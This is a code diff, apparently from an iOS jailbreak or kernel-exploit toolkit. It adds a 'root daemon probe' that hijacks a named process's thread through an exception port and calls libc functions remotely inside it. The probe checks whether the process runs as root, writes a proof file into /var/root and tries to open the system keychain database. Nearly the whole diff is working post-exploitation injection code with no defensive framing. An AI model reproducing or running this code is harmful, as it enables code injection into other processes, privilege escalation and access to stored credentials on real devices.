@@ -1005,9 +1005,81 @@ static BOOL RCDuoRunSandboxExtension(RCDuoAddressSpace* space, uint64_t targetTa
 
 
 static BOOL gRCRunPtraceHelperMode = NO;
+static int gRCCustomProbeMode = 0;
 static pid_t gRCHelperTargetPid = 0;
 static char gRCHelperExePath[1024] = {0};
 static char gRCHelperOutPath[1024] = {0};
+
+
+static BOOL RCDuoRunRootDaemonProbe(RCDuoAddressSpace* space, uint64_t targetTask, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+                                    RCDuoExceptionMessage* pending, BOOL* pendingActive, const char* targetName, krw_log_block_t logger, NSError** error) {
+    dlopen("/usr/lib/system/libsystem_c.dylib", RTLD_NOW | RTLD_GLOBAL);
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
+    uint64_t getuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getuid");
+    uint64_t geteuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "geteuid");
+    uint64_t openFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "open");
+    uint64_t writeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "write");
+    uint64_t closeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "close");
+    uint64_t errFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "__error");
+    if (!mallocFn || !setjmpFn || !getuidFn || !openFn || !writeFn || !closeFn) {
+        RCLog(logger, @"ROOTPROBE symbols missing");
+        return NO;
+    }
+    uint64_t mArgs[1] = {0x4000}, rbuf = 0;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, mArgs, 1, NULL, 0, &rbuf, error, @"rp-malloc") || !rbuf || rbuf > kDuoUserVAMask) {
+        RCLog(logger, @"ROOTPROBE malloc failed");
+        return NO;
+    }
+    uint64_t zArgs[1] = {0}, uid = 999999, euid = 999999;
+    RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, getuidFn, zArgs, 0, NULL, 0, &uid, error, @"rp-getuid");
+    RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, geteuidFn, zArgs, 0, NULL, 0, &euid, error, @"rp-geteuid");
+    RCLog(logger, @"ROOTPROBE name=%s uid=%llu euid=%llu", targetName, (unsigned long long)uid, (unsigned long long)euid);
+
+    if (uid == 0 && openFn && writeFn && closeFn) {
+        char path[512]; snprintf(path, sizeof(path), "/var/root/rc_root_proof_%s.txt", targetName);
+        char body[512]; snprintf(body, sizeof(body), "ROOT RC PROOF name=%s uid=0 ok\n", targetName);
+        if (RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x100, path, strlen(path) + 1, error, @"rp-wp") &&
+            RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x400, body, strlen(body) + 1, error, @"rp-wb")) {
+            uint64_t oArgs[3] = {rbuf + 0x100, 0x601, 0644};
+            uint64_t fd = 0xffffffffffffffffULL;
+            RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, openFn, oArgs, 3, NULL, 0, &fd, error, @"rp-open");
+            int64_t ifd = (int64_t)fd;
+            if (ifd >= 0 && ifd < 65536) {
+                uint64_t wArgs[3] = {(uint64_t)ifd, rbuf + 0x400, strlen(body)};
+                uint64_t wret = 0;
+                RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, writeFn, wArgs, 3, NULL, 0, &wret, error, @"rp-write");
+                uint64_t cArgs[1] = {(uint64_t)ifd}, cret = 0;
+                RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, closeFn, cArgs, 1, NULL, 0, &cret, error, @"rp-close");
+                RCLog(logger, @"ROOTPROBE WRITE /var/root FILE OK name=%s fd=%lld wrote=%lld", targetName, (long long)ifd, (long long)(int64_t)wret);
+            } else {
+                uint64_t ep = 0, ev = 0;
+                RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, errFn, zArgs, 0, NULL, 0, &ep, NULL, @"rp-ep");
+                if (ep && ep < kDuoUserVAMask) RCDuoReadRemoteUserBytes(targetTask, ep, &ev, 4, NULL, @"rp-ev");
+                RCLog(logger, @"ROOTPROBE open /var/root failed name=%s errno=%llu", targetName, (unsigned long long)ev);
+            }
+        }
+        const char* kp = "/private/var/Keychains/keychain-2.db";
+        if (RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x100, kp, strlen(kp) + 1, error, @"rp-wkp")) {
+            uint64_t oArgs2[3] = {rbuf + 0x100, 0, 0}, fd2 = 0xffffffffffffffffULL;
+            RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, openFn, oArgs2, 3, NULL, 0, &fd2, error, @"rp-openkc");
+            int64_t ifd2 = (int64_t)fd2;
+            if (ifd2 >= 0 && ifd2 < 65536) {
+                uint64_t cArgs[1] = {(uint64_t)ifd2};
+                RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, closeFn, cArgs, 1, NULL, 0, NULL, error, @"rp-closekc");
+                RCLog(logger, @"ROOTPROBE KEYCHAIN OPEN OK name=%s", targetName);
+            } else {
+                uint64_t ep = 0, ev = 0;
+                RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, errFn, zArgs, 0, NULL, 0, &ep, NULL, @"rp-kep");
+                if (ep && ep < kDuoUserVAMask) RCDuoReadRemoteUserBytes(targetTask, ep, &ev, 4, NULL, @"rp-kev");
+                RCLog(logger, @"ROOTPROBE keychain open fail name=%s errno=%llu", targetName, (unsigned long long)ev);
+            }
+        }
+    }
+    return YES;
+}
+
 
 static BOOL RCDuoRunPtraceHelperSpawn(RCDuoAddressSpace* space, uint64_t targetTask, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
                                       RCDuoExceptionMessage* pending, BOOL* pendingActive, krw_log_block_t logger, NSError** error) {
@@ -1282,7 +1354,9 @@ static BOOL RCRunDuoSession(const char* targetName, BOOL runOverlay, BOOL runSbx
                                             &remotePID, &operationError, @"getpid");
     pid_t observedPID = (pid_t)remotePID;
     BOOL overlayPassed = getpidPassed && observedPID == springBoardPID;
-    if (overlayPassed && gRCRunPtraceHelperMode) {
+    if (overlayPassed && gRCCustomProbeMode == 1) {
+        overlayPassed = RCDuoRunRootDaemonProbe(&addressSpace, targetTask, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, targetName, logger, &operationError);
+    } else if (overlayPassed && gRCRunPtraceHelperMode) {
         overlayPassed = RCDuoRunPtraceHelperSpawn(&addressSpace, targetTask, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
     } else if (overlayPassed && runSbx) {
         overlayPassed = RCDuoRunSandboxExtension(&addressSpace, targetTask, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, targetName, logger, &operationError);
@@ -1807,5 +1881,13 @@ BOOL krw_duo_springboard_ptrace_helper(int targetPid, const char* exePath, const
     gRCRunPtraceHelperMode = YES;
     BOOL ok = RCDuoRunOneTarget("SpringBoard", NO, NO, logger, error);
     gRCRunPtraceHelperMode = NO;
+    return ok;
+}
+
+BOOL krw_duo_custom_probe_for_name(const char* name, krw_log_block_t logger, NSError** error) {
+    if (!name || !*name) return NO;
+    gRCCustomProbeMode = 1;
+    BOOL ok = RCDuoRunOneTarget(name, NO, NO, logger, error);
+    gRCCustomProbeMode = 0;
     return ok;
 }
